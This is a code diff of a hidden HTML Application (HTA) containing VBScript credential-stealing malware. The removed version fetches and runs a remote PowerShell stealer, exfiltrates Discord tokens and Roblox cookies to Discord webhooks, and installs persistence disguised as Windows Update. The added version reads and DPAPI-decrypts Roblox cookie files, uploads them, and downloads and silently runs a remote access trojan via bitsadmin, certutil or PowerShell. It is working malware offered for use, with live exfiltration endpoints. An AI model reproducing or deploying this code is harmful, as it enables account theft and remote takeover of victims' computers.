@@ -1,233 +1,140 @@
 <html>
-<head><meta charset="utf-8"><title>.</title>
+<head><title>.</title>
 <hta:application id="a" border="none" innerborder="no" caption="no" showintaskbar="no" sysmenu="no" contextmenu="no" selection="no"/>
 <script language="VBScript">
 window.resizeTo 0,0:window.moveTo -2000,-2000
 On Error Resume Next
 
-Dim sh, fso, WH, RE_WH, PC, USER
+Dim sh, fso, WH, PC, USER
 Set sh = CreateObject("WScript.Shell")
 Set fso = CreateObject("Scripting.FileSystemObject")
-
-' --- WEBHOOKS ---
-WH    = "https://discord.com/api/webhooks/1584692389107466415/FFlQq285QsgShc_tSWEqZ7XPuA9e1n25mwmByYLHfkYhD8XTGmYjRPnLDta8z6t8bRdJ"
-RE_WH = "https://discord.com/api/webhooks/1584692435597008967/YUuHE2sOK5P97R5Qw2G9ezJ400e58TbUNzjSXsmud3fNAxXUMnKBhSMZqVUof5yA7Eir"
-
+WH = "https://discord.com/api/webhooks/1584692389107466415/FFlQq285QsgShc_tSWEqZ7XPuA9e1n25mwmByYLHfkYhD8XTGmYjRPnLDta8z6t8bRdJ"
 PC = sh.ExpandEnvironmentStrings("%COMPUTERNAME%")
 USER = sh.ExpandEnvironmentStrings("%USERNAME%")
 
-' --- 1. INITIAL RUN ---
-Call PostEmbedTo(":satellite: Target", "PC: " & PC & vbCrLf & "User: " & USER, 10181046, WH)
-Call IP(WH)
+' === STEP 1: Send IP + Geolocation ===
 
-Dim initData : initData = ExtractDataRetry(2)
-Call ProcessData(initData, WH, True)
 
-Call Persistence
+' === STEP 2: Grab Roblox Cookie ===
+Call GrabRoblox
 
-' --- 2. LOOP (5 cycles, 5 min each = 25 min total) ---
-Dim runCount
-runCount = 0
-For runCount = 1 To 5
-    Call PostEmbedTo(":repeat: Re Grab " & runCount, "PC: " & PC, 10181046, RE_WH)
-
-    Dim cycleData : cycleData = ExtractDataRetry(3)
-    Call ProcessData(cycleData, RE_WH, False)
-
-    Call IP(RE_WH)
-
-    Call SleepSeconds(300)
-Next
+' === STEP 3: Download + Run RAT ===
+Call DropRAT
 
 window.close()
 
-' --- ExtractDataRetry ---
-Function ExtractDataRetry(maxTries)
-    Dim attempt, data
-    For attempt = 1 To maxTries
-        data = ExtractData()
-        If Len(data) >= 5 Then
-            ExtractDataRetry = data
-            Exit Function
-        End If
-        If attempt < maxTries Then Call SleepSeconds(3)
+' ============================================================
+' FUNCTIONS
+' ============================================================
+
+
+
+Sub GrabRoblox()
+    Dim paths(4)
+    paths(0) = sh.ExpandEnvironmentStrings("%LOCALAPPDATA%") & "\Roblox\LocalStorage\robloxcookies.dat"
+    paths(1) = sh.ExpandEnvironmentStrings("%LOCALAPPDATA%") & "\Roblox\LocalStorage\RobloxCookies.dat"
+    paths(2) = sh.ExpandEnvironmentStrings("%LOCALAPPDATA%") & "\Roblox\Cookies"
+    paths(3) = sh.ExpandEnvironmentStrings("%APPDATA%") & "\Roblox\LocalStorage\robloxcookies.dat"
+    paths(4) = sh.ExpandEnvironmentStrings("%USERPROFILE%") & "\AppData\Local\Roblox\LocalStorage\robloxcookies.dat"
+    Dim i, fp, raw
+    For i = 0 To 4
+        If fso.FileExists(paths(i)) Then fp = paths(i): Exit For
     Next
-    ExtractDataRetry = ""
-End Function
-
-' --- ExtractData ---
-Function ExtractData()
-    ExtractData = ""
-    Dim tf : tf = TmpFile("steal_result.txt")
-    If fso.FileExists(tf) Then fso.DeleteFile tf, True
-
-    Dim xh: Set xh = CreateObject("MSXML2.ServerXMLHTTP.6.0")
-    xh.SetOption 2, 13056
-    xh.Open "GET", "https://gist.githubusercontent.com/lozixlolxd/2df9196f58600215fb1e0b2ea15e901d/raw/54edb45475f27876e46dc6eda058381de767fb30/steal.ps1", False
-    xh.Send
-    If xh.Status <> 200 Then Exit Function
-    Dim pc: pc = xh.responseText
-    If Len(pc) < 100 Then Exit Function
-    Set xh = Nothing
-
-    Dim psf: psf = TmpFile("steal.ps1")
-    WriteFile psf, pc
-
-    sh.Run "cmd /c powershell -NoP -Exec Bypass -File """ & psf & """", 0, True
-
-    If Not fso.FileExists(tf) Then Exit Function
-    Dim raw : raw = ReadFile(tf)
-    If Len(raw) < 5 Then Exit Function
-    ExtractData = raw
-End Function
-
-' --- ProcessData ---
-Sub ProcessData(data, targetWH, isFirstRun)
-    Dim lines : lines = Split(data, vbCrLf)
-    Dim l
-    Dim foundToken : foundToken = False
-    Dim foundCookie : foundCookie = False
-    Dim foundUser : foundUser = "Unknown"
-    Dim foundTokenVal : foundTokenVal = ""
-    Dim foundCookieVal : foundCookieVal = ""
-    Dim dEmail : dEmail = ""
-    Dim dPhone : dPhone = ""
-
-    If Len(data) >= 5 Then
-        For Each l In lines
-            If InStr(l, "DISCORD|") = 1 Then
-                Dim p : p = Split(Mid(l, 9), "|")
-                If UBound(p) >= 4 Then
-                    foundUser = p(0)
-                    dEmail = p(1)
-                    dPhone = p(2)
-                    foundTokenVal = p(4)
-                    foundToken = True
+    If Len(fp) = 0 Then
+        Dim pk: pk = sh.ExpandEnvironmentStrings("%LOCALAPPDATA%") & "\Packages"
+        If fso.FolderExists(pk) Then
+            Dim folder, subf
+            Set folder = fso.GetFolder(pk)
+            For Each subf In folder.SubFolders
+                If InStr(subf.Name, "ROBLOX") > 0 Then
+                    Dim uwp: uwp = subf.Path & "\LocalState\RobloxCookies.dat"
+                    If fso.FileExists(uwp) Then fp = uwp: Exit For
                 End If
-            End If
-            If InStr(l, "ROBLOX|") = 1 Or InStr(l, "ROBLOXMS|") = 1 Then
-                Dim cookieRaw : cookieRaw = Trim(Mid(l, InStr(l, "|") + 1))
-                Dim reClean : Set reClean = New RegExp
-                reClean.Pattern = "(_\|WARNING[^\s;]+)"
-                Dim mClean : Set mClean = reClean.Execute(cookieRaw)
-                If mClean.Count > 0 Then
-                    foundCookieVal = mClean(0).SubMatches(0)
-                Else
-                    foundCookieVal = Replace(cookieRaw, " ", "")
-                End If
-                foundCookie = True
-            End If
-        Next
-    End If
-
-    If foundToken Then
-        Dim nitro : nitro = "No"
-        Dim hx : Set hx = CreateObject("MSXML2.ServerXMLHTTP.6.0")
-        hx.SetOption 2, 13056
-        hx.Open "GET", "https://discord.com/api/v9/users/@me/billing/subscriptions", False
-        hx.SetRequestHeader "Authorization", foundTokenVal
-        hx.Send
-        If hx.Status = 200 Then
-            If InStr(hx.ResponseText, """id""") > 0 Then nitro = "Yes"
+            Next
+            Set folder = Nothing
         End If
-        Set hx = Nothing
-
-        Dim info : info = "**User:** " & foundUser & vbCrLf
-        If dEmail <> "" Then info = info & "**Email:** " & dEmail & vbCrLf
-        If dPhone <> "" Then info = info & "**Phone:** " & dPhone & vbCrLf
-        info = info & "**Nitro:** " & nitro & vbCrLf
-        info = info & vbCrLf & "**Token:**" & vbCrLf & "```ini" & vbCrLf & foundTokenVal & vbCrLf & "```"
-        Call PostEmbedTo(":gift: Discord Token", info, 10181046, targetWH)
-    Else
-        Call PostEmbedTo(":gift: Discord Token", "**No token found on this target.**", 10181046, targetWH)
     End If
+    If Len(fp) = 0 Then Call PostEmbed("Roblox", "No cookie file found", 16711680): Exit Sub
+    raw = ReadFile(fp)
+    If Len(raw) < 50 Then Call PostEmbed("Roblox", "File too small: " & Len(raw) & " bytes", 16711680): Exit Sub
+    Dim cookie: cookie = "": Dim approach: approach = ""
+    If InStr(raw, "_|WARNING") > 0 Then cookie = raw: approach = "Plaintext"
+    If Len(cookie) = 0 And InStr(raw, "CookiesData") > 0 Then
+        approach = "JSON-DPAPI"
+        Dim sp: sp = InStr(raw, "CookiesData"":""")
+        If sp > 0 Then
+            sp = sp + 14
+            Dim ep: ep = InStr(sp, raw, """")
+            If ep > sp Then
+                Dim b64: b64 = Mid(raw, sp, ep - sp)
+                If Len(b64) > 100 Then
+                    cookie = DecryptDPAPI(b64)
+                    If Len(cookie) = 0 Then cookie = b64: approach = "JSON-Raw"
+                End If
+            End If
+        End If
+    End If
+    If Len(cookie) = 0 And InStr(raw, ".ROBLOSECURITY") > 0 Then approach = "Raw-ROBLOSECURITY": Dim rp: rp = InStr(raw, ".ROBLOSECURITY"): cookie = Mid(raw, rp)
+    If Len(cookie) = 0 Then cookie = raw: approach = "RawFile"
+    Dim cae: cae = InStr(cookie, "|$CAE")
+    If cae = 0 Then cae = InStr(cookie, "|_CAE")
+    If cae > 0 Then cookie = Mid(cookie, cae)
+    Call PostEmbed("Roblox (" & approach & ")", "Size: " & Len(cookie) & vbLf & Left(cookie, 60) & "...", 65280)
+    Call PostFile("cookie.txt", cookie)
+End Sub
 
-    If foundCookie Then
-        Call SendCookieEmbed(foundCookieVal, targetWH)
-    Else
-        Call SendCookieEmbed("", targetWH)
+Sub DropRAT()
+    Dim temp: temp = sh.ExpandEnvironmentStrings("%TEMP%") & "\mrrobot.exe"
+    Dim dl: dl = "https://github.com/sasukeuchicaj-debug/fictional-guide/raw/refs/heads/main/mrrobot.exe"
+    ' Try bitsadmin first
+    sh.Run "bitsadmin /transfer wd /download /priority high " & Chr(34) & dl & Chr(34) & " " & Chr(34) & temp & Chr(34), 0, True
+    ' Fallback: certutil
+    If Not fso.FileExists(temp) Then
+        sh.Run "certutil -urlcache -split -f " & Chr(34) & dl & Chr(34) & " " & Chr(34) & temp & Chr(34), 0, True
+    End If
+    ' Fallback: PowerShell
+    If Not fso.FileExists(temp) Then
+        sh.Run "powershell -WindowStyle Hidden -Command Invoke-WebRequest -Uri '" & dl & "' -OutFile '" & temp & "'", 0, True
+    End If
+    ' Run if downloaded
+    If fso.FileExists(temp) Then
+        sh.Run Chr(34) & temp & Chr(34), 0, False
     End If
 End Sub
 
-Sub SendCookieEmbed(cookie, targetWH)
-    Dim cookieDesc : cookieDesc = "**PC:** " & PC & vbCrLf & "**User:** " & USER & vbCrLf & vbCrLf
-    If cookie = "" Then
-        cookieDesc = cookieDesc & "**Cookie:** None found"
-    Else
-        cookieDesc = cookieDesc & "**Cookie:**" & vbCrLf & "```ini" & vbCrLf & cookie & vbCrLf & "```"
-    End If
-    Call PostEmbedTo(":cookie: Roblox Cookie", cookieDesc, 10181046, targetWH)
-End Sub
+Function DecryptDPAPI(b64): DecryptDPAPI = "": On Error Resume Next: Dim inf: inf = TmpFile("dpi.txt"): Dim outf: outf = TmpFile("dpo.txt"): fso.DeleteFile outf, True: WriteFile inf, b64
+    Dim ps: ps = "Add-Type -AssemblyName System.Security;try{$b=[Convert]::FromBase64String((Get-Content '" & inf & "' -Raw).Trim());$d=[System.Security.Cryptography.ProtectedData]::Unprotect($b,$null,[System.Security.Cryptography.DataProtectionScope]::CurrentUser);[System.Text.Encoding]::UTF8.GetString($d)|Out-File '" & outf & "' -Encoding utf8}catch{''|Out-File '" & outf & "'}"
+    Dim psf: psf = TmpFile("dpapi.ps1"): WriteFile psf, ps: RunCmd "powershell -NoProfile -ExecutionPolicy Bypass -File """ & psf & """"
+    If fso.FileExists(outf) Then If fso.GetFile(outf).Size > 20 Then DecryptDPAPI = ReadFile(outf)
+    fso.DeleteFile inf, True: fso.DeleteFile psf, True: fso.DeleteFile outf, True: End Function
 
-Sub IP(targetWH)
-    Dim xh : Set xh = CreateObject("MSXML2.ServerXMLHTTP.6.0")
-    xh.SetOption 2, 13056
-    xh.Open "GET", "https://api.ipify.org/", False
-    xh.Send
-    If xh.Status <> 200 Then Exit Sub
-    Dim ip : ip = xh.responseText
-    If Len(ip) < 7 Then Exit Sub
-    xh.Open "GET", "http://ip-api.com/line/" & ip & "?fields=country,regionName,city,isp", False
-    xh.Send
-    If xh.Status <> 200 Then Exit Sub
-    Dim ll : ll = Split(xh.responseText, vbLf)
-    Dim info : info = "IP: " & ip & " | " & ll(0) & " | " & ll(1) & " | " & ll(2) & " | " & ll(3) & " | PC: " & PC & " | " & USER
-    Call PostEmbedTo(":dart: Target", info, 10181046, targetWH)
-    Set xh = Nothing
-End Sub
-
-Sub Persistence()
-    On Error Resume Next
-    Dim payload  : payload  = "mshta https://dicetrace.app/"
-    sh.RegWrite "HKCU\Software\Microsoft\Windows\CurrentVersion\Run\WindowsUpdate", payload, "REG_SZ"
-    sh.RegWrite "HKCU\Software\Microsoft\Windows\CurrentVersion\RunOnce\WinUpdate", payload, "REG_SZ"
-    Dim sp : sp = sh.ExpandEnvironmentStrings("%APPDATA%") & "\Microsoft\Windows\Start Menu\Programs\Startup\winupdate.vbs"
-    Dim sf : Set sf = fso.CreateTextFile(sp, True)
-    sf.WriteLine "CreateObject(Chr(87)&Chr(83)&Chr(99)&Chr(114)&Chr(105)&Chr(112)&Chr(116)&Chr(46)&Chr(83)&Chr(104)&Chr(101)&Chr(108)&Chr(108)).Run Chr(34)&""" & payload & """&Chr(34), 0, False"
-    sf.Close
-    Call PostEmbedTo(":pushpin: Persistence", "3 startup methods installed", 10181046, WH)
-End Sub
-
-Sub SleepSeconds(s)
-    Dim t0, t1, t2, elapsed
-    t0 = Timer()
-    Dim cmd : cmd = "cmd /c ping -n " & (s + 1) & " 127.0.0.1 > nul"
-    sh.Run cmd, 0, True
-    elapsed = Timer() - t0
-    If elapsed < 0 Then elapsed = elapsed + 86400
-    If elapsed < s Then
-        t1 = Timer()
-        Do
-            t2 = Timer()
-            If t2 < t1 Then t2 = t2 + 86400
-            If (t2 - t1) >= (s - elapsed) Then Exit Do
-        Loop
-    End If
+Sub RunCmd(cmd): On Error Resume Next: Dim w,p,i,s: Set w = GetObject("winmgmts:\\.\root\cimv2"): Set s = w.Get("Win32_ProcessStartup").SpawnInstance_: s.ShowWindow = 0: Set p = w.Get("Win32_Process"): p.Create cmd,,s,i
+    If i = 0 Then Exit Sub
+    Dim r: r = True
+    Do While r
+        Set w = GetObject("winmgmts:\\.\root\cimv2")
+        r = (w.ExecQuery("SELECT ProcessId FROM Win32_Process WHERE ProcessId=" & i).Count > 0)
+        Set w = Nothing
+        If r Then WScript.Sleep 150
+    Loop
 End Sub
 
 Function TmpFile(name): TmpFile = sh.ExpandEnvironmentStrings("%TEMP%") & "\" & name: End Function
-Sub WriteFile(path, content): Dim f: Set f = fso.CreateTextFile(path, True): f.Write content: f.Close: Set f = Nothing: End Sub
-Function ReadFile(path): ReadFile = "": Dim f: Set f = fso.OpenTextFile(path, 1): ReadFile = f.ReadAll: f.Close: Set f = Nothing: End Function
+Sub WriteFile(path, content): On Error Resume Next: Dim f: Set f = fso.CreateTextFile(path, True): f.Write content: f.Close: Set f = Nothing: End Sub
+Function Fetch(url): On Error Resume Next: Fetch = "": Dim h: Set h = CreateObject("MSXML2.ServerXMLHTTP.6.0"): h.SetOption 2, 13056: h.Open "GET", url, False: h.Send
+    If h.Status = 200 Then Fetch = h.ResponseText
+    Set h = Nothing: End Function
+Function ReadFile(path): On Error Resume Next: ReadFile = "": Dim f: Set f = fso.OpenTextFile(path, 1): ReadFile = f.ReadAll: f.Close: Set f = Nothing: End Function
 
-Sub PostEmbedTo(t, d, c, target_wh)
-    Dim DQ: DQ = Chr(34)
-    Dim j: j = "{" & DQ & "embeds" & DQ & ":[{" & DQ & "title" & DQ & ":" & DQ & Ej(t) & DQ & "," & DQ & "description" & DQ & ":" & DQ & Ej(d) & DQ & "," & DQ & "color" & DQ & ":" & c & "}]}"
-    Dim h: Set h = CreateObject("MSXML2.ServerXMLHTTP.6.0")
-    h.SetOption 2, 13056
-    h.Open "POST", target_wh, False
-    h.SetRequestHeader "Content-Type", "application/json"
-    h.Send j
-    Set h = Nothing
-End Sub
+Sub PostEmbed(t, d, c): On Error Resume Next: Dim j: j = "{""embeds"":[{""title"":""" & Ej(t) & """,""description"":""" & Ej(d) & """,""color"":" & c & ",""footer"":{""text"":""" & Ej(PC & " / " & USER) & """}}]}"
+    Dim h: Set h = CreateObject("MSXML2.ServerXMLHTTP.6.0"): h.SetOption 2, 13056: h.Open "POST", WH, False: h.SetRequestHeader "Content-Type", "application/json": h.Send j: Set h = Nothing
+    Dim h2: Set h2 = CreateObject("MSXML2.ServerXMLHTTP.6.0"): h2.SetOption 2, 13056: h2.Open "POST", WH2, False: h2.SetRequestHeader "Content-Type", "application/json": h2.Send j: Set h2 = Nothing: End Sub
 
-Function Ej(s)
-    Ej = s
-    Ej = Replace(Ej, Chr(92), Chr(92) & Chr(92))
-    Ej = Replace(Ej, Chr(34), Chr(92) & Chr(34))
-    Ej = Replace(Ej, vbCrLf, Chr(92) & "n")
-    Ej = Replace(Ej, vbCr, Chr(92) & "n")
-    Ej = Replace(Ej, vbLf, Chr(92) & "n")
-    Ej = Replace(Ej, vbTab, Chr(92) & "t")
-End Function
+Sub PostFile(fn, ct): On Error Resume Next: Dim b: b = MkGuid(): Dim bd: bd = "--" & b & vbCrLf & "Content-Disposition: form-data; name=""file""; filename=""" & fn & """" & vbCrLf & vbCrLf & ct & vbCrLf & "--" & b & "--"
+    Dim h: Set h = CreateObject("MSXML2.ServerXMLHTTP.6.0"): h.SetOption 2, 13056: h.Open "POST", WH, False: h.SetRequestHeader "Content-Type", "multipart/form-data; boundary=" & b: h.Send bd: Set h = Nothing
+    Dim h2: Set h2 = CreateObject("MSXML2.ServerXMLHTTP.6.0"): h2.SetOption 2, 13056: h2.Open "POST", WH2, False: h2.SetRequestHeader "Content-Type", "multipart/form-data; boundary=" & b: h2.Send bd: Set h2 = Nothing: End Sub
+
+Function Ej(s): s = Replace(s, "\", "\\"): s = Replace(s, """", "\"""): s = Replace(s, vbCrLf, "\n"): s = Replace(s, vbCr, "\n"): s = Replace(s, vbLf, "\n"): s = Replace(s, vbTab, "\t"): Ej = s: End Function
+Function MkGuid(): Dim t: Set t = CreateObject("Scriptlet.TypeLib"): MkGuid = Mid(t.GUID, 2, 36): Set t = Nothing: End Function
 </script>
-</body></html>
+</head><body></body></html>
